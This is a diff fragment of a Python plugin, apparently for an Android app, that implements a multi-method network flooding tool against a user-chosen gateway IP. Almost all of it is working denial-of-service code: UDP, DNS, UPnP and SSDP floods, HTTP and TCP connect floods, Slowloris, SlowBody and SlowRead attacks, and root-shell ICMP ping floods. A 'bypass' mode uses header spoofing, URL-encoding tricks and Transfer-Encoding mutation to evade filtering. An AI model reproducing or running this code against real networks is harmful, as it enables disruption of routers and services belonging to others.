+                           spacing=6, fill_max_width=True)])]
+        return ui.scaffold(title=self.L("cust_title"), content=ui.column(ch, padding=16, spacing=12))
+
+    def _open_mixed_settings(self):
+        self.navigate("mixed_settings")
+
+    def _set_mixed_setting(self, key, value):
+        if not key.startswith("mixed_"):
+            return
+        setattr(self, key, bool(value))
+        self.set_setting(key, bool(value))
+        self.refresh()
+
+    def _set_method(self, method):
+        if method in ("L2 (Root)", "ICMP") and not (self.has_root or self.has_shizuku):
+            self.toast(self.L("t_need_l2") if method == "L2 (Root)" else self.L("t_need_icmp"))
+            if self._shizuku_service:
+                self._request_shizuku_permission()
+            return
+        self.method = method
+        self.set_setting("method", method)
+        self.refresh()
+
+    def _set_gateway(self, value):
+        self.gateway = value.strip()
+        self._subnet_warned = False
+        if is_valid_ip(self.gateway):
+            self.set_setting("gateway", self.gateway)
+
+    def _set_port(self, value):
+        try:
+            p = int(str(value).strip())
+            if 1 <= p <= 65535:
+                self.port = p
+                self.set_setting("port", self.port)
+        except Exception:
+            pass
+
+    def _set_udp_threads(self, v):
+        mu, _ = self._get_max_limits()
+        self.udp_threads = max(16, min(mu, int(v)))
+        self.set_setting("udp_threads", self.udp_threads)
+        self.refresh()
+
+    def _set_tcp_threads(self, v):
+        _, mt = self._get_max_limits()
+        self.tcp_threads = max(4, min(mt, int(v)))
+        self.set_setting("tcp_threads", self.tcp_threads)
+        self.refresh()
+
+    def _set_duration(self, value):
+        try:
+            s = str(value).strip()
+            d = int(float(s)) if "." in s else int(s)
+            if d >= 0:
+                self.duration = d
+                self.set_setting("duration", self.duration)
+                self.refresh()
+        except Exception:
+            pass
+
+    def _set_throttle(self, v):
+        self.throttle_ignore = bool(v)
+        self.set_setting("throttle_ignore", self.throttle_ignore)
+        self.refresh()
+
+    def _set_bypass_mode(self, v):
+        self.bypass_mode = bool(v)
+        self.set_setting("bypass_mode", self.bypass_mode)
+        self.refresh()
+
+    def _get_evasion_request_parts(self):
+        if not self.bypass_mode:
+            return [f"GET / HTTP/1.1\r\nHost: {self.gateway}\r\nUser-Agent: Mozilla/5.0\r\nConnection: close\r\n\r\n".encode()]
+        method = random.choice(["GET", "POST", "HEAD", "OPTIONS"])
+        base = random.choice(HTTP_PATHS)
+        pc = []
+        for c in base:
+            r = random.random()
+            if r < 0.2:
+                pc.append(f"%{ord(c):02x}")
+            elif r < 0.35:
+                pc.append(f"%{ord(c):02X}")
+            elif r < 0.45:
+                pc.append(f"%25{ord(c):02x}")
+            elif r < 0.55:
+                pc.append(c.upper() if c.isalpha() else c)
+            else:
+                pc.append(c)
+        path = "".join(pc) + f"?_nc={random.randint(10000, 99999)}&t={int(time.time())}&r={os.urandom(4).hex()}"
+        octs = self.gateway.split('.')
+        subnet = ".".join(octs[:3]) if len(octs) == 4 else "192.168.1"
+        fip = f"{subnet}.{random.randint(2, 254)}"
+        pool = [f"X-Forwarded-For: {fip}", f"Client-IP: {fip}", f"X-Real-IP: {fip}",
+                f"X-Original-URL: {base}", f"X-Rewrite-URL: {base}", f"X-Override-URL: {base}",
+                f"X-Forwarded-Host: {self.gateway}", f"Forwarded: for={fip};host={self.gateway}",
+                "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+                "Accept-Language: ru-RU,ru;q=0.9,en-US;q=0.8", "Accept-Encoding: gzip, deflate, br",
+                "Cache-Control: no-cache, no-store, must-revalidate", "Pragma: no-cache",
+                f"Cookie: session_id={os.urandom(8).hex()}; lang=ru", "Sec-CH-UA-Mobile: ?0",
+                'Sec-CH-UA-Platform: "Windows"', "Sec-Fetch-Dest: document", "Sec-Fetch-Mode: navigate",
+                "Connection: keep-alive"]
+        if random.random() < 0.3:
+            pool += ["Transfer-Encoding: chunked", "Transfer-Encoding: identity"]
+        random.shuffle(pool)
+        pool = [mutate_header_case(h) for h in pool]
+        hv = random.choice(["HTTP/1.1", "HTTP/1.1", "HTTP/1.1", "HTTP/1.0"])
+        return [f"{method} {path} {hv}\r\nHost: {self.gateway}\r\nUser-Agent: {generate_random_user_agent()}\r\n".encode(),
+                ("\r\n".join(pool) + "\r\n\r\n").encode()]
+
+    def _toggle_stress(self):
+        if self.running:
+            self._stop_stress()
+        else:
+            self._start_stress()
+
+    def _effective_counts(self):
+        mu, mt = self._get_max_limits()
+        eu = max(16, min(self.udp_threads, mu))
+        et = max(4, min(self.tcp_threads, mt))
+        cap = self._sock_ceiling - 8
+        if eu + et > cap:
+            et = max(4, cap - eu)
+            if eu + et > cap:
+                eu = max(16, cap - et)
+            self._log(self.L("l_cap", u=eu, t=et), "WARN")
+        return eu, et
+
+    def _start_stress(self):
+        if not self._stress_lock.acquire(blocking=False):
+            return
+        try:
+            if self.running:
+                return
+            if not is_valid_ip(self.gateway):
+                self.toast(self.L("t_ip_bad"))
+                self._log(self.L("l_ip_bad"), "ERR")
+                return
+            if self.method in ("L2 (Root)", "ICMP") and not (self.has_root or self.has_shizuku):
+                self.toast(self.L("t_need_l2") if self.method == "L2 (Root)" else self.L("t_need_icmp"))
+                self._log(self.L("l_l2_denied" if self.method == "L2 (Root)" else "l_icmp_denied"), "ERR")
+                if self._shizuku_service:
+                    self._request_shizuku_permission()
+                return
+            _, ip, _ = self._get_wifi_info()
+            if self._subnet_mismatch(ip) and not self._subnet_warned:
+                self._log(self.L("l_subnet", g=self.gateway, ip=ip), "WARN")
+                self._subnet_warned = True
+            eu, et = self._effective_counts()
+            self._run_id += 1
+            self.running = True
+            self.stop_flag = False
+            self.time_left = self.duration
+            self.pps = 0
+            self.pps_history = []
+            self._last_l2_time = 0.0
+            self._last_l2_ok_time = 0.0
+            self._l2_throttle_until = 0.0
+            self._shell_diag = ""
+            self._set_vitality("vit_measuring")
+            with self.stats_lock:
+                self.stats = {k: 0 for k in self.stats}
+                self.fails = {k: 0 for k in self.fails}
+            with self._threads_lock:
+                self.threads = []
+            with self.sockets_lock:
+                self.sockets = []
+            dur = f"{self.duration}s" if self.duration > 0 else "inf"
+            bp = " [Bypass 5.1]" if self.bypass_mode else ""
+            threading.Thread(target=self._ui_and_timer_loop, daemon=True).start()
+            threading.Thread(target=self._vitality_monitor_loop, daemon=True).start()
+            if self.method == "Mixed":
+                tm, um = self._get_mixed_tcp_methods(), self._get_mixed_udp_methods()
+                shell_icmp = self.mixed_icmp and (self.has_root or self.has_shizuku)
+                shell_l2 = self.mixed_l2 and (self.has_root or self.has_shizuku)
+                if not tm and not um and not shell_icmp and not shell_l2:
+                    self.toast(self.L("t_mix_empty"))
+                    self.running = False
+                    return
+                self._log(self.L("l_start_mix", b=bp, t=et, u=eu, g=self.gateway, p=self.port), "OK")
+                if tm:
+                    threading.Thread(target=self._spawn_workers_async, args=(self._mixed_tcp_worker, et), daemon=True).start()
+                if um:
+                    threading.Thread(target=self._spawn_workers_async, args=(self._mixed_udp_worker, eu), daemon=True).start()
+                if shell_icmp:
+                    threading.Thread(target=self._spawn_workers_async, args=(self._icmp_worker, ICMP_POOL), daemon=True).start()
+                if shell_l2:
+                    threading.Thread(target=self._spawn_workers_async, args=(self._l2_worker, L2_POOL), daemon=True).start()
+                self.toast(self.L("t_start_mix", t=et, u=eu))
+            else:
+                mmap = {"UDP": self._udp_worker, "CONNECT": self._connect_worker, "HTTP": self._http_worker,
+                        "Hold": self._hold_worker, "Slowloris": self._slowloris_worker, "SlowBody": self._slowbody_worker,
+                        "SlowRead": self._slowread_worker, "UPnP XML": self._upnp_worker, "SSDP": self._ssdp_worker,
+                        "DNS Flood": self._dns_worker, "ICMP": self._icmp_worker, "L2 (Root)": self._l2_worker}
+                w = mmap.get(self.method, self._udp_worker)
+                if self.method in ("ICMP", "L2 (Root)"):
+                    n = ICMP_POOL if self.method == "ICMP" else L2_POOL
+                elif self.method in ["CONNECT", "HTTP", "Hold", "Slowloris", "SlowBody", "SlowRead"]:
+                    n = et
+                else:
+                    n = eu
+                self._log(self.L("l_start", m=self.method, b=bp, n=n, d=dur, g=self.gateway, p=self.port), "OK")
+                threading.Thread(target=self._spawn_workers_async, args=(w, n), daemon=True).start()
+                self.toast(self.L("t_start", m=self.method, n=n))
+            self.refresh()
+        finally:
+            self._stress_lock.release()
+
+    def _spawn_workers_async(self, worker, count):
+        rid = self._run_id
+        for i in range(count):
+            if self.stop_flag or self._run_id != rid:
+                break
+            try:
+                t = threading.Thread(target=worker, args=(i,), daemon=True)
+                t.start()
+                with self._threads_lock:
+                    self.threads.append(t)
+            except Exception as e:
+                self._record_error("ThreadSpawn", e)
+                break
+            if i % 30 == 0:
+                time.sleep(0.002)
+
+    def _stop_stress(self):
+        if not self.running and not self.stop_flag:
+            return
+        self.stop_flag = True
+        self.running = False
+        peak = max(self.pps_history) if self.pps_history else self.pps
+        self.pps = 0
+        with self.stats_lock:
+            snap = dict(self.stats)
+        self._log(self.L("l_stop", s=snap), "INFO")
+        self._save_session(peak)
+
+        def cleanup():
+            deadline = time.monotonic() + 1.0
+            with self._threads_lock:
+                ts = list(self.threads)
+            for t in ts:
+                remaining = deadline - time.monotonic()
+                if remaining <= 0:
+                    break
+                try:
+                    t.join(timeout=min(0.05, remaining))
+                except Exception:
+                    pass
+            with self.sockets_lock:
+                for s in list(self.sockets):
+                    self._safe_close_socket(s)
+                self.sockets.clear()
+            with self._threads_lock:
+                self.threads = [t for t in self.threads if t.is_alive()]
+            self._log(self.L("l_cleanup"), "OK")
+            self.refresh()
+        threading.Thread(target=cleanup, daemon=True).start()
+        self.refresh()
+        self.toast(self.L("t_stop"))
+
+    def _batch_udp_worker(self, idx, stat, port_fn, pay_fn, batch=30, pause=0.002):
+        rid = self._run_id
+        if not is_valid_ip(self.gateway):
+            return
+        target = (self.gateway, port_fn())
+        sock = None
+        try:
+            sock = self._new_socket(socket.AF_INET, socket.SOCK_DGRAM)
+            if sock is None:
+                self._record_error(stat + "_Init", OSError("EMFILE budget"))
+                return
+            sock.setblocking(False)
+            self._track_socket(sock)
+        except Exception as e:
+            self._record_error(stat + "_Init", e)
+            return
+        local = 0
+        backoff = 0.001
+        while not self.stop_flag and self._run_id == rid:
+            try:
+                for _ in range(batch):
+                    if self.stop_flag or self._run_id != rid:
+                        break
+                    try:
+                        sock.sendto(pay_fn(), target)
+                        local += 1
+                        backoff = 0.001
+                    except (BlockingIOError, socket.error) as e:
+                        s = str(e)
+                        if "ENOBUFS" in s or "EMFILE" in s or "No buffer space" in s:
+                            backoff = min(0.2, backoff * 2)
+                        time.sleep(backoff)
+                        break
+                if local:
+                    with self.stats_lock:
+                        self.stats[stat] += local
+                    local = 0
+                if not self.throttle_ignore:
+                    time.sleep(pause)
+            except Exception as e:
+                if idx == 0 and random.random() < 0.05:
+                    self._record_error(stat, e)
+                time.sleep(0.01)
+                break
+        if local:
+            with self.stats_lock:
+                self.stats[stat] += local
+        self._untrack_socket(sock)
+        self._safe_close_socket(sock)
+
+    def _udp_worker(self, idx):
+        self._batch_udp_worker(idx, "udp", lambda: self.port,
+                               lambda: random.choice([build_random_dns_query(), JUNK_PAYLOADS[0]]) if (self.bypass_mode or self.port == 53) else random.choice(JUNK_PAYLOADS))
+
+    def _dns_worker(self, idx):
+        self._batch_udp_worker(idx, "dns", lambda: 53 if self.port == 80 else self.port, build_random_dns_query)
+
+    def _upnp_worker(self, idx):
+        self._batch_udp_worker(idx, "upnp", lambda: 1900 if self.port == 80 else self.port,
+                               lambda: build_upnp_soap_payload(self.gateway), batch=25)
+
+    def _ssdp_worker(self, idx):
+        self._batch_udp_worker(idx, "ssdp", lambda: 1900 if self.port == 80 else self.port,
+                               lambda: build_ssdp_msearch(self.gateway), batch=50, pause=0.001)
+
+    def _tcp_loop_worker(self, idx, stat, fn):
+        rid = self._run_id
+        if not is_valid_ip(self.gateway):
+            return
+        backoff = 0.002
+        while not self.stop_flag and self._run_id == rid:
+            sock = None
+            try:
+                self._bypass_jitter()
+                sock = self._new_socket(socket.AF_INET, socket.SOCK_STREAM)
+                if sock is None:
+                    self._record_error(stat, OSError("EMFILE budget"))
+                    time.sleep(0.05)
+                    continue
+                sock.settimeout(0.5)
+                sock.connect((self.gateway, self.port))
+                self._harden_socket(sock)
+                fn(sock)
+                with self.stats_lock:
+                    self.stats[stat] += 1
+                backoff = 0.002
+                if not self.throttle_ignore:
+                    time.sleep(0.002)
+            except Exception as e:
+                if idx == 0 and random.random() < 0.05:
+                    self._record_error(stat, e)
+                s = str(e)
+                if "ENOBUFS" in s or "EMFILE" in s:
+                    backoff = min(0.2, backoff * 2)
+                    time.sleep(backoff)
+            finally:
+                self._safe_close_socket(sock)
+
+    def _connect_worker(self, idx):
+        self._tcp_loop_worker(idx, "connect", lambda s: [s.send(p) for p in self._get_evasion_request_parts()])
+
+    def _http_worker(self, idx):
+        def fn(s):
+            parts = self._get_evasion_request_parts()
+            for i, p in enumerate(parts):
+                s.sendall(p)
+                if len(parts) > 1 and i == 0:
+                    time.sleep(0.0005)
+        self._tcp_loop_worker(idx, "http", fn)
+
+    def _holdish_worker(self, idx, stat, setup, loop_n, delay, payload_fn):
+        rid = self._run_id
+        if not is_valid_ip(self.gateway):
+            return
+        while not self.stop_flag and self._run_id == rid:
+            sock = None
+            try:
+                self._bypass_jitter()
+                sock = self._new_socket(socket.AF_INET, socket.SOCK_STREAM)
+                if sock is None:
+                    self._record_error(stat, OSError("EMFILE budget"))
+                    time.sleep(0.05)
+                    continue
+                sock.settimeout(1.2)
+                sock.connect((self.gateway, self.port))
+                self._harden_socket(sock)
+                self._track_socket(sock)
+                sock.send(setup)
+                for _ in range(loop_n):
+                    if self.stop_flag or self._run_id != rid:
+                        break
+                    sock.send(payload_fn())
+                    with self.stats_lock:
+                        self.stats[stat] += 1
+                    time.sleep(delay() if callable(delay) else delay)
+            except Exception as e:
+                if idx == 0 and random.random() < 0.05:
+                    self._record_error(stat, e)
+                time.sleep(0.5)
+            finally:
+                self._untrack_socket(sock)
+                self._safe_close_socket(sock)
+
+    def _hold_worker(self, idx):
+        self._holdish_worker(idx, "hold", b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n", 5, 1.0,
+                             lambda: f"X-k-{random.randint(1, 999)}: {random.randint(1, 999)}\r\n".encode())
+
+    def _slowloris_worker(self, idx):
+        self._holdish_worker(idx, "hold", b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n", 10,
+                             lambda: random.uniform(1.0, 2.0),
+                             lambda: f"X-a-{random.randint(1, 999)}: {random.randint(1, 999)}\r\n".encode())
+
+    def _slowbody_worker(self, idx):
+        self._holdish_worker(idx, "hold", b"POST /login HTTP/1.1\r\nHost: " + self.gateway.encode() +
+                             b"\r\nContent-Length: 65536\r\nContent-Type: application/x-www-form-urlencoded\r\n\r\n",
+                             8, 1.0, lambda: b"chunk=1&")
+
+    def _slowread_worker(self, idx):
+        rid = self._run_id
+        if not is_valid_ip(self.gateway):
+            return
+        while not self.stop_flag and self._run_id == rid:
+            sock = None
+            try:
+                self._bypass_jitter()
+                sock = self._new_socket(socket.AF_INET, socket.SOCK_STREAM)
+                if sock is None:
+                    self._record_error("SlowRead", OSError("EMFILE budget"))
+                    time.sleep(0.05)
+                    continue
+                sock.settimeout(2.0)
+                sock.connect((self.gateway, self.port))
+                self._harden_socket(sock)
+                self._track_socket(sock)
+                sock.sendall(f"GET / HTTP/1.1\r\nHost: {self.gateway}\r\nUser-Agent: {generate_random_user_agent()}\r\nAccept: text/html\r\nConnection: keep-alive\r\n\r\n".encode())
+                sock.settimeout(5.0)
+                for _ in range(20):
+                    if self.stop_flag or self._run_id != rid:
+                        break
+                    try:
+                        d = sock.recv(1)
+                        if not d:
+                            break
+                    except socket.timeout:
+                        break
+                    with self.stats_lock:
+                        self.stats["slowread"] += 1
+                    time.sleep(0.5)
+            except Exception as e:
+                if idx == 0 and random.random() < 0.05:
+                    self._record_error("SlowRead", e)
+                time.sleep(0.5)
+            finally:
+                self._untrack_socket(sock)
+                self._safe_close_socket(sock)
+
+    def _icmp_worker(self, idx):
+        rid = self._run_id
+        if not (self.has_root or self.has_shizuku):
+            self._log(self.L("l_icmp_denied"), "ERR")
+            return
+        if not is_valid_ip(self.gateway):
+            return
+        sg = shlex.quote(self.gateway.strip())
+        cmd = f"ping -c 10 -f -s 1400 {sg}" if self.has_root else f"ping -c 10 -s 1400 {sg}"
+        fails = 0
+        while not self.stop_flag and self._run_id == rid:
+            ok, out = self._exec_shell(cmd)
+            if ok:
+                fails = 0
+                self._shell_diag = ""
+                with self.stats_lock:
+                    self.stats["icmp"] += 10
+                time.sleep(0.1 if not self.throttle_ignore else 0.05)
+            else:
+                fails += 1
+                self._shell_diag = (out[:60] or "denied")
+                if fails <= 2 and idx == 0:
+                    self._record_error("ICMP", RuntimeError(out[:35] or "denied"))
+                if fails >= 4:
+                    if idx == 0:
+                        self._log(self.L("l_icmp_fail", d=self._shell_diag), "ERR")
+                    break
+                time.sleep(0.5)
+
+    def _l2_worker(self, idx):
+        rid = self._run_id
+        if not (self.has_root or self.has_shizuku):
+            self._log(self.L("l_l2_denied"), "ERR")
+            return
+        fails = 0
+        while not self.stop_flag and self._run_id == rid:
+            now = time.monotonic()
+            if now < self._l2_throttle_until:
+                time.sleep(min(1.0, self._l2_throttle_until - now))
+                continue
+            if now - self._last_l2_time < 1.5:
+                time.sleep(0.2)
+                continue
+            self._last_l2_time = now
+            ok, out = self._exec_shell("cmd wifi start-scan")
+            if ok:
+                fails = 0
+                self._shell_diag = ""
+                self._last_l2_ok_time = time.monotonic()
+                with self.stats_lock:
+                    self.stats["l2"] += 1
+                time.sleep(0.3 if not self.throttle_ignore else 0.1)
+            else:
+                low = out.lower()
+                if "throttl" in low or "scan request" in low:
+                    self._l2_throttle_until = time.monotonic() + L2_THROTTLE_BACKOFF
+                    self._shell_diag = out[:60]
+                    if idx == 0:
+                        self._log(self.L("l_throttle", s=int(L2_THROTTLE_BACKOFF)), "WARN")
+                    time.sleep(1.0)
+                    continue
+                fails += 1
+                self._shell_diag = (out[:60] or "denied")
+                if fails <= 2 and idx == 0:
+                    self._record_error("L2", RuntimeError(out[:35] or "denied"))
+                if fails >= 5:
+                    if idx == 0:
+                        self._log(self.L("l_l2_fail", d=self._shell_diag), "ERR")
+                    break
+                time.sleep(2.0)
+
+    def _mixed_tcp_worker(self, idx):
+        rid = self._run_id
+        m = self._get_mixed_tcp_methods()
+        if not m:
+            return
+        while not self.stop_flag and self._run_id == rid:
+            random.choice(m)(idx)
+            time.sleep(0.005)
+
+    def _mixed_udp_worker(self, idx):
+        rid = self._run_id
+        m = self._get_mixed_udp_methods()
+        if not m:
+            return
+        while not self.stop_flag and self._run_id == rid:
+            f = random.choice(m)
+            for _ in range(random.randint(5, 10)):
+                if self.stop_flag or self._run_id != rid:
+                    return
+                f(idx)
+            time.sleep(0.002)
+
+    def _udp_shot(self, idx, stat, port, payload):
+        sock = None
+        try:
+            sock = self._new_socket(socket.AF_INET, socket.SOCK_DGRAM)
+            if sock is None:
+                self._record_error(stat + " (Mixed)", OSError("EMFILE budget"))
+                return
+            sock.setblocking(False)
+            sock.sendto(payload, (self.gateway, port))
+            with self.stats_lock:
+                self.stats[stat] += 1
+        except Exception as e:
+            if idx == 0 and random.random() < 0.05:
+                self._record_error(stat + " (Mixed)", e)
+        finally:
+            self._safe_close_socket(sock)
+
+    def _udp_once(self, idx):
+        if is_valid_ip(self.gateway):
+            self._udp_shot(idx, "udp", self.port,
+                           build_random_dns_query() if self.bypass_mode else random.choice(JUNK_PAYLOADS))
+
+    def _dns_once(self, idx):
+        if is_valid_ip(self.gateway):
+            self._udp_shot(idx, "dns", 53, build_random_dns_query())
+
+    def _upnp_once(self, idx):
+        if is_valid_ip(self.gateway):
+            self._udp_shot(idx, "upnp", 1900, build_upnp_soap_payload(self.gateway))
+
+    def _ssdp_once(self, idx):
+        if is_valid_ip(self.gateway):
+            self._udp_shot(idx, "ssdp", 1900, build_ssdp_msearch(self.gateway))
+
+    def _tcp_shot(self, idx, stat, fn):
+        sock = None
+        try:
+            self._bypass_jitter()
+            sock = self._new_socket(socket.AF_INET, socket.SOCK_STREAM)
+            if sock is None:
+                self._record_error(stat + " (Mixed)", OSError("EMFILE budget"))
+                return
+            sock.settimeout(0.4)
+            sock.connect((self.gateway, self.port))
+            self._harden_socket(sock)
+            fn(sock)
+            with self.stats_lock:
+                self.stats[stat] += 1
+        except Exception as e:
+            if idx == 0 and random.random() < 0.05:
+                self._record_error(stat + " (Mixed)", e)
+        finally:
+            self._safe_close_socket(sock)
+
+    def _connect_once(self, idx):
+        if is_valid_ip(self.gateway):
+            self._tcp_shot(idx, "connect", lambda s: [s.send(p) for p in self._get_evasion_request_parts()])
+
+    def _http_once(self, idx):
+        if is_valid_ip(self.gateway):
+            self._tcp_shot(idx, "http", lambda s: [s.sendall(p) for p in self._get_evasion_request_parts()])
+
+    def _hold_once(self, idx):
+        def fn(s):
+            s.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n")
+            s.send(b"X-keep: 1\r\n")
+            time.sleep(0.5)
+        if is_valid_ip(self.gateway):
+            self._tcp_shot(idx, "hold", fn)
+
+    def _slowloris_once(self, idx):
+        def fn(s):
+            s.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n")
+            for _ in range(3):
+                if self.stop_flag:
+                    break
+                s.send(f"X-b-{random.randint(1, 99)}: a\r\n".encode())
+                time.sleep(0.4)
+        if is_valid_ip(self.gateway):
+            self._tcp_shot(idx, "hold", fn)
+
+    def _slowbody_once(self, idx):
+        def fn(s):
+            s.send(b"POST /login HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\nContent-Length: 1024\r\n\r\n")
+            s.send(b"data=1")
+            time.sleep(0.4)
+        if is_valid_ip(self.gateway):
+            self._tcp_shot(idx, "hold", fn)
+
+    def _slowread_once(self, idx):
+        if not is_valid_ip(self.gateway):
+            return
+        sock = None
+        try:
+            self._bypass_jitter()
+            sock = self._new_socket(socket.AF_INET, socket.SOCK_STREAM)
+            if sock is None:
+                self._record_error("SlowRead (Mixed)", OSError("EMFILE budget"))
+                return
+            sock.settimeout(1.0)
+            sock.connect((self.gateway, self.port))
+            self._harden_socket(sock)
+            self._track_socket(sock)
+            sock.sendall(f"GET / HTTP/1.1\r\nHost: {self.gateway}\r\nConnection: keep-alive\r\n\r\n".encode())
+            sock.settimeout(2.0)
+            for _ in range(5):
+                if self.stop_flag:
+                    break
+                try:
+                    d = sock.recv(1)
+                    if not d:
+                        break
+                except socket.timeout:
+                    break
+                with self.stats_lock:
+                    self.stats["slowread"] += 1
+                time.sleep(0.3)
+        except Exception as e:
+            if idx == 0 and random.random() < 0.05:
+                self._record_error("SlowRead (Mixed)", e)
+        finally:
+            self._untrack_socket(sock)
+            self._safe_close_socket(sock)
+
+    def on_plugin_disable(self):
+        self.stop_flag = True
+        self.running = False
+
+    def on_plugin_unload(self):
+        self.stop_flag = True
+        self.running = False
+        deadline = time.monotonic() + 0.5
+        with self._threads_lock:
+            ts = list(self.threads)
+        for t in ts:
+            remaining = deadline - time.monotonic()
+            if remaining <= 0:
+                break
+            try:
+                t.join(timeout=min(0.05, remaining))
+            except Exception:
+                pass
+        with self.sockets_lock:
+            for s in list(self.sockets):
+                self._safe_close_socket(s)
+            self.sockets.clear()
+        with self._threads_lock:
+            self.threads.clear()
